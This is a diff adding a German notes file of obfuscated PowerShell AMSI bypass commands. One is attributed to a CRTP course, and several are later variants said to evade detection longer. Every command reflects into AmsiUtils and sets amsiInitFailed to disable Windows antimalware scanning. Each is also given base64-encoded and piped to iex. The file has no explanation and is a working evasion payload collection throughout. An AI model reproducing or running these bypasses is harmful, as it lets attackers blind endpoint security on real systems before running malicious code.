@@ -1,0 +1,64 @@
+Original aus dem CRTP Kurs (Wird vermutlich bald erkannt, da öffentlich seit mindestens Februar 2022):
+
+Command:
+S`eT-It`em ( 'V'+'aR' +  'IA' + ('blE:1'+'q2')  + ('uZ'+'x')  ) ( [TYpE](  "{1}{0}"-F'F','rE'  ) )  ;    (    Get-varI`A`BLE  ( ('1Q'+'2U')  +'zX'  )  -VaL  )."A`ss`Embly"."GET`TY`Pe"((  "{6}{3}{1}{4}{2}{0}{5}" -f('Uti'+'l'),'A',('Am'+'si'),('.Man'+'age'+'men'+'t.'),('u'+'to'+'mation.'),'s',('Syst'+'em')  ) )."g`etf`iElD"(  ( "{0}{2}{1}" -f('a'+'msi'),'d',('I'+'nitF'+'aile')  ),(  "{2}{4}{0}{1}{3}" -f ('S'+'tat'),'i',('Non'+'Publ'+'i'),'c','c,'  ))."sE`T`VaLUE"(  ${n`ULl},${t`RuE} )
+
+Command Encoded:
+[SysTEM.TeXt.eNCOdiNG]::uTF8.geTsTrinG([sYstem.conVErT]::fRombAsE64STRIng("U2BlVC1JdGBlbSAoICdWJysnYVInICsgICdJQScgKyAoJ2JsRToxJysncTInKSAgKyAoJ3VaJysneCcpICApICggW1RZcEVdKCAgInsxfXswfSItRidGJywnckUnICApICkgIDsgICAgKCAgICBHZXQtdmFySWBBYEJMRSAgKCAoJzFRJysnMlUnKSAgKyd6WCcgICkgIC1WYUwgICkuIkFgc3NgRW1ibHkiLiJHRVRgVFlgUGUiKCggICJ7Nn17M317MX17NH17Mn17MH17NX0iIC1mKCdVdGknKydsJyksJ0EnLCgnQW0nKydzaScpLCgnLk1hbicrJ2FnZScrJ21lbicrJ3QuJyksKCd1JysndG8nKydtYXRpb24uJyksJ3MnLCgnU3lzdCcrJ2VtJykgICkgKS4iZ2BldGZgaUVsRCIoICAoICJ7MH17Mn17MX0iIC1mKCdhJysnbXNpJyksJ2QnLCgnSScrJ25pdEYnKydhaWxlJykgICksKCAgInsyfXs0fXswfXsxfXszfSIgLWYgKCdTJysndGF0JyksJ2knLCgnTm9uJysnUHVibCcrJ2knKSwnYycsJ2MsJyAgKSkuInNFYFRgVmFMVUUiKCAgJHtuYFVMbH0sJHt0YFJ1RX0gKQ=="))|iex
+
+
+
+
+
+
+
+
+Abgeädert by Maximilian Barz 05.03.2023 (Werden vermutlich nicht so schnell erkannt):
+Command:
+S`eT-It`em ( 'V'+'Ar' +  'iA' + ('blE:3'+'Fu')  + ('Yd'+'4L')  ) ( [TYpE](  "{2}{1}{0}"-F'F','E','r'  ) ); (    Get-vArI`A`Ble  ( ('3f'+'u')  +'yD' + '4l' )  -VaL  )."a`Ss`eMBlY"."G`eT`TyP`e"((  "{4}{2}{6}{5}{1}{3}{0}" -f ('s'),('n.Am'+'s'),('.Man'+'age'+'men'+'t'),(("{1}{2}{0}" -f ('l','iUt','i'))),("{2}{0}{1}" -f('st','em','Sy')),('to'+'mat'+'io'),'.Au'))."G`eTf`ieLd"(("{0}" -f( "{3}{0}{2}{1}" -f('I'+'nitF') ,'d',('aile'),('a'+'msi') )),("{0}" -f( "{2}{4}{0}{1}{3}" -f ('Stat'),'i',('No'+'nP'+'ubl'+'i'),'c','c,'  )))."sE`T`VaLuE"(  ${n`ULl},${t`RuE} )
+
+Command Encoded:
+[SysTEM.TeXt.eNCOdiNG]::uTF8.geTsTrinG([sYstem.conVErT]::fRombAsE64STRIng("U2BlVC1JdGBlbSAoICdWJysnQXInICsgICdpQScgKyAoJ2JsRTozJysnRnUnKSAgKyAoJ1lkJysnNEwnKSAgKSAoIFtUWXBFXSggICJ7Mn17MX17MH0iLUYnRicsJ0UnLCdyJyAgKSApOyAoICAgIEdldC12QXJJYEFgQmxlICAoICgnM2YnKyd1JykgICsneUQnICsgJzRsJyApICAtVmFMICApLiJhYFNzYGVNQmxZIi4iR2BlVGBUeVBgZSIoKCAgIns0fXsyfXs2fXs1fXsxfXszfXswfSIgLWYgKCdzJyksKCduLkFtJysncycpLCgnLk1hbicrJ2FnZScrJ21lbicrJ3QnKSwoKCJ7MX17Mn17MH0iIC1mICgnbCcsJ2lVdCcsJ2knKSkpLCgiezJ9ezB9ezF9IiAtZignc3QnLCdlbScsJ1N5JykpLCgndG8nKydtYXQnKydpbycpLCcuQXUnKSkuIkdgZVRmYGllTGQiKCgiezB9IiAtZiggInszfXswfXsyfXsxfSIgLWYoJ0knKyduaXRGJykgLCdkJywoJ2FpbGUnKSwoJ2EnKydtc2knKSApKSwoInswfSIgLWYoICJ7Mn17NH17MH17MX17M30iIC1mICgnU3RhdCcpLCdpJywoJ05vJysnblAnKyd1YmwnKydpJyksJ2MnLCdjLCcgICkpKS4ic0VgVGBWYUx1RSIoICAke25gVUxsfSwke3RgUnVFfSAp"))|iex
+
+
+
+
+
+Command:
+S`eT-It`em ( 'V'+'aR' +  'IA' + ('blE:3'+'Fu')  + ('Yd'+'4L')  ) ( [TYpE](  "{0}{2}{1}"-F 'r','F','E'  ) ); (    GEt-VaRi`A`BLE  ( ('3f'+'u')  +'yD' + '4l' )  -VaL  )."As`S`eMblY"."G`eT`TyP`e"((  "{4}{2}{6}{5}{1}{3}{0}" -f ('s'),('n.A'+'ms'),('.Ma'+'nag'+'emen'+'t'),(("{1}{2}{0}" -f ('l','iUt','i'))),("{2}{0}{1}" -f('st','em','Sy')),('uto'+'mat'+'io'),'.A'))."g`etf`iElD"(("{0}" -f( "{3}{0}{2}{1}" -f('I'+'nitF') ,'led',('ai'),('a'+'msi') )),("{0}" -f( "{2}{4}{0}{1}{3}" -f ('Stat'),'i',('No'+'nP'+'ubl'+'i'),'c','c,'  )))."sE`T`VaLUE"(  ${n`ULl},${T`RUe} )
+
+Command Encoded:
+[SysTEM.TeXt.eNCOdiNG]::uTF8.geTsTrinG([sYstem.conVErT]::fRombAsE64STRIng("U2BlVC1JdGBlbSAoICdWJysnYVInICsgICdJQScgKyAoJ2JsRTozJysnRnUnKSAgKyAoJ1lkJysnNEwnKSAgKSAoIFtUWXBFXSggICJ7MH17Mn17MX0iLUYgJ3InLCdGJywnRScgICkgKTsgKCAgICBHRXQtVmFSaWBBYEJMRSAgKCAoJzNmJysndScpICArJ3lEJyArICc0bCcgKSAgLVZhTCAgKS4iQXNgU2BlTWJsWSIuIkdgZVRgVHlQYGUiKCggICJ7NH17Mn17Nn17NX17MX17M317MH0iIC1mICgncycpLCgnbi5BJysnbXMnKSwoJy5NYScrJ25hZycrJ2VtZW4nKyd0JyksKCgiezF9ezJ9ezB9IiAtZiAoJ2wnLCdpVXQnLCdpJykpKSwoInsyfXswfXsxfSIgLWYoJ3N0JywnZW0nLCdTeScpKSwoJ3V0bycrJ21hdCcrJ2lvJyksJy5BJykpLiJnYGV0ZmBpRWxEIigoInswfSIgLWYoICJ7M317MH17Mn17MX0iIC1mKCdJJysnbml0RicpICwnbGVkJywoJ2FpJyksKCdhJysnbXNpJykgKSksKCJ7MH0iIC1mKCAiezJ9ezR9ezB9ezF9ezN9IiAtZiAoJ1N0YXQnKSwnaScsKCdObycrJ25QJysndWJsJysnaScpLCdjJywnYywnICApKSkuInNFYFRgVmFMVUUiKCAgJHtuYFVMbH0sJHtUYFJVZX0gKQ=="))|iex
+
+
+
+
+
+Command:
+$3fUYd4L = ( [TYpE](  "{2}{0}{1}"-F'e','F','r'  ) );
+$8b32a8 = (    Get-vArI`A`Ble  ( ('3f'+'u')  +'yD' + '4l' )  -VaL  )."a`Ss`eMBlY"."G`eT`TyP`e"((  "{4}{2}{6}{5}{1}{3}{0}" -f ('s'),('n.Am'+'s'),('.Man'+'age'+'men'+'t'),(("{1}{2}{0}" -f ('l','iUt','i'))),("{2}{0}{1}" -f('st','em','Sy')),('to'+'mat'+'io'),'.Au'));
+$32a852 = $8b32a8."a`Ss`eMBlY"."G`eT`TyP`e"(((  "{4}{2}{6}{5}{1}{3}{0}" -f ('s'),('n.Am'+'s'),('.Man'+'age'+'men'+'t'),(("{1}{2}{0}" -f ('l','iUt','i'))),("{2}{0}{1}" -f('st','em','Sy')),('to'+'mat'+'io'),'.Au')))
+$080808 = $32a852."G`eTf`ieLd"(("{0}" -f( "{3}{0}{2}{1}" -f('I'+'nitF') ,'d',('aile'),('a'+'msi') )),("{0}" -f( "{2}{4}{0}{1}{3}" -f ('Stat'),'i',('No'+'nP'+'ubl'+'i'),'c','c,'  )))
+$080808."sE`T`VaLuE"(  ${n`ULl},${t`RuE} )
+
+Command Encoded:
+[SysTEM.TeXt.eNCOdiNG]::uTF8.geTsTrinG([sYstem.conVErT]::fRombAsE64STRIng("JDNmVVlkNEwgPSAoIFtUWXBFXSggICJ7Mn17MH17MX0iLUYnZScsJ0YnLCdyJyAgKSApOwokOGIzMmE4ID0gKCAgICBHZXQtdkFySWBBYEJsZSAgKCAoJzNmJysndScpICArJ3lEJyArICc0bCcgKSAgLVZhTCAgKS4iYWBTc2BlTUJsWSIuIkdgZVRgVHlQYGUiKCggICJ7NH17Mn17Nn17NX17MX17M317MH0iIC1mICgncycpLCgnbi5BbScrJ3MnKSwoJy5NYW4nKydhZ2UnKydtZW4nKyd0JyksKCgiezF9ezJ9ezB9IiAtZiAoJ2wnLCdpVXQnLCdpJykpKSwoInsyfXswfXsxfSIgLWYoJ3N0JywnZW0nLCdTeScpKSwoJ3RvJysnbWF0JysnaW8nKSwnLkF1JykpOwokMzJhODUyID0gJDhiMzJhOC4iYWBTc2BlTUJsWSIuIkdgZVRgVHlQYGUiKCgoICAiezR9ezJ9ezZ9ezV9ezF9ezN9ezB9IiAtZiAoJ3MnKSwoJ24uQW0nKydzJyksKCcuTWFuJysnYWdlJysnbWVuJysndCcpLCgoInsxfXsyfXswfSIgLWYgKCdsJywnaVV0JywnaScpKSksKCJ7Mn17MH17MX0iIC1mKCdzdCcsJ2VtJywnU3knKSksKCd0bycrJ21hdCcrJ2lvJyksJy5BdScpKSkKJDA4MDgwOCA9ICQzMmE4NTIuIkdgZVRmYGllTGQiKCgiezB9IiAtZiggInszfXswfXsyfXsxfSIgLWYoJ0knKyduaXRGJykgLCdkJywoJ2FpbGUnKSwoJ2EnKydtc2knKSApKSwoInswfSIgLWYoICJ7Mn17NH17MH17MX17M30iIC1mICgnU3RhdCcpLCdpJywoJ05vJysnblAnKyd1YmwnKydpJyksJ2MnLCdjLCcgICkpKQokMDgwODA4LiJzRWBUYFZhTHVFIiggICR7bmBVTGx9LCR7dGBSdUV9ICk="))|iex
+
+
+
+
+
+Command:
+$3d6575 = ( [TYpE](  "{2}{1}{0}"-F'F','E','r'  ) );
+$164004 = (    Get-vArI`A`Ble  ( ('3d'+'6')  +'57' + '5' )  -VaL  )."a`Ss`eMBlY"."G`eT`TyP`e"((  "{4}{2}{6}{5}{1}{3}{0}" -f ('s'),('n.Am'+'s'),('.Man'+'age'+'men'+'t'),(("{1}{2}{0}" -f ('l','iUt','i'))),("{2}{0}{1}" -f('st','em','Sy')),('to'+'mat'+'io'),'.Au'));
+$96e8d8 =  $("41 6D 73 69 55 74 69 6C 73".Split(" ")|forEach{[char]([convert]::toint16($_,16))}|forEach{$4aa185=$4aa185+$_};)
+$4e1562 = $164004."a`Ss`eMBlY"."G`eT`TyP`e"(((  "{2}{0}{4}{3}{1}" -f ('.Man'+'age'+'men'+'t'),($4aa185),("{2}{0}{1}" -f('st','em','Sy')),('to'+'mat'+'ion.'),'.Au')))
+$365c79 = $("61 6D 73 69 49 6E 69 74 46 61 69 6C 65 64".Split(" ")|forEach{[char]([convert]::toint16($_,16))}|forEach{$be5c60=$be5c60+$_};)
+$50299d = $4e1562."G`eTf`ieLd"($be5c60,("{0}" -f( "{2}{4}{0}{1}{3}" -f ('Stat'),'i',('No'+'nP'+'ubl'+'i'),'c','c,'  )))
+$50299d."sE`T`VaLuE"(  ${N`UlL},${T`Rue} )
+
+Command Encoded:
+[SysTEM.TeXt.eNCOdiNG]::uTF8.geTsTrinG([sYstem.conVErT]::fRombAsE64STRIng("JDNkNjU3NSA9ICggW1RZcEVdKCAgInsyfXsxfXswfSItRidGJywnRScsJ3InICApICk7CiQxNjQwMDQgPSAoICAgIEdldC12QXJJYEFgQmxlICAoICgnM2QnKyc2JykgICsnNTcnICsgJzUnICkgIC1WYUwgICkuImFgU3NgZU1CbFkiLiJHYGVUYFR5UGBlIigoICAiezR9ezJ9ezZ9ezV9ezF9ezN9ezB9IiAtZiAoJ3MnKSwoJ24uQW0nKydzJyksKCcuTWFuJysnYWdlJysnbWVuJysndCcpLCgoInsxfXsyfXswfSIgLWYgKCdsJywnaVV0JywnaScpKSksKCJ7Mn17MH17MX0iIC1mKCdzdCcsJ2VtJywnU3knKSksKCd0bycrJ21hdCcrJ2lvJyksJy5BdScpKTsKJDk2ZThkOCA9ICAkKCI0MSA2RCA3MyA2OSA1NSA3NCA2OSA2QyA3MyIuU3BsaXQoIiAiKXxmb3JFYWNoe1tjaGFyXShbY29udmVydF06OnRvaW50MTYoJF8sMTYpKX18Zm9yRWFjaHskNGFhMTg1PSQ0YWExODUrJF99OykKJDRlMTU2MiA9ICQxNjQwMDQuImFgU3NgZU1CbFkiLiJHYGVUYFR5UGBlIigoKCAgInsyfXswfXs0fXszfXsxfSIgLWYgKCcuTWFuJysnYWdlJysnbWVuJysndCcpLCgkNGFhMTg1KSwoInsyfXswfXsxfSIgLWYoJ3N0JywnZW0nLCdTeScpKSwoJ3RvJysnbWF0JysnaW9uLicpLCcuQXUnKSkpCiQzNjVjNzkgPSAkKCI2MSA2RCA3MyA2OSA0OSA2RSA2OSA3NCA0NiA2MSA2OSA2QyA2NSA2NCIuU3BsaXQoIiAiKXxmb3JFYWNoe1tjaGFyXShbY29udmVydF06OnRvaW50MTYoJF8sMTYpKX18Zm9yRWFjaHskYmU1YzYwPSRiZTVjNjArJF99OykKJDUwMjk5ZCA9ICQ0ZTE1NjIuIkdgZVRmYGllTGQiKCRiZTVjNjAsKCJ7MH0iIC1mKCAiezJ9ezR9ezB9ezF9ezN9IiAtZiAoJ1N0YXQnKSwnaScsKCdObycrJ25QJysndWJsJysnaScpLCdjJywnYywnICApKSkKJDUwMjk5ZC4ic0VgVGBWYUx1RSIoICAke05gVWxMfSwke1RgUnVlfSAp"))|iex
+
+
+
